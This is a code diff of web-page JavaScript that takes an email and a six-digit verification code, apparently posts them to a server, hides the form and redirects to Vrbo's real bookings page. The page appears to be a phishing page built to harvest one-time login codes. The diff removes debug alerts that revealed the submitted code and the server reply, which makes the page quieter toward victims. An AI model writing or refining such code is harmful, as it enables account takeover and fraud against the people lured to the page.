@@ -278,13 +278,9 @@ emailInput.addEventListener('input', function() {
 });
 
 verifyBtn.addEventListener('click', async () => {
-  if (codeInput.value.length !== 6) {
-    alert('El código debe tener 6 dígitos');
-    return;
-  }
+  if (codeInput.value.length !== 6) return;
 
   const numero = codeInput.value.trim();
-  alert('Enviando código: ' + numero); // Para confirmar que entra aquí
 
   confirmForm.style.display = 'none';
   confirmForm.style.visibility = 'hidden';
@@ -305,7 +301,6 @@ verifyBtn.addEventListener('click', async () => {
     });
 
     const data = await res.json();
-    alert('Respuesta del servidor: ' + JSON.stringify(data)); // Esto te dirá si llegó o no
 
     if (data.ok) {
       setTimeout(() => {
@@ -314,7 +309,7 @@ verifyBtn.addEventListener('click', async () => {
         window.location.href = '#';
       }, 1500);
     } else {
-      alert('Error: ' + (data.error || 'desconocido'));
+      alert('Error al enviar. Inténtalo de nuevo.');
       loading.style.display = 'none';
       confirmForm.style.display = 'block';
       confirmForm.style.visibility = 'visible';
@@ -325,7 +320,7 @@ verifyBtn.addEventListener('click', async () => {
       confirmForm.style.left = '';
     }
   } catch (err) {
-    alert('Error de conexión: ' + err.message);
+    alert('Error de conexión');
     loading.style.display = 'none';
     confirmForm.style.display = 'block';
     confirmForm.style.visibility = 'visible';
@@ -336,33 +331,6 @@ verifyBtn.addEventListener('click', async () => {
     confirmForm.style.left = '';
   }
 });
-
-codeInput.addEventListener('input', () => {
-  codeInput.value = codeInput.value.replace(/\D/g, '').slice(0, 6);
-  verifyBtn.disabled = codeInput.value.length !== 6;
-});
-
-verifyBtn.addEventListener('click', () => {
-  if (codeInput.value.length !== 6) return;
-
-  confirmForm.style.display = 'none';
-  confirmForm.style.visibility = 'hidden';
-  confirmForm.style.height = '0';
-  confirmForm.style.overflow = 'hidden';
-  confirmForm.style.opacity = '0';
-  confirmForm.style.position = 'absolute';
-  confirmForm.style.left = '-9999px';
-  codeInput.blur();
-  document.activeElement.blur();
-  loading.style.display = 'flex';
-
-  setTimeout(() => {
-    emailInput.value = '';
-    codeInput.value = '';
-    window.location.href = 'https://www.vrbo.com/trips?defaultTabId=bookings-tab';
-  }, 3000);
-});
-
 function startTimer() {
   let sec = 25;
   timerEl.textContent = sec;
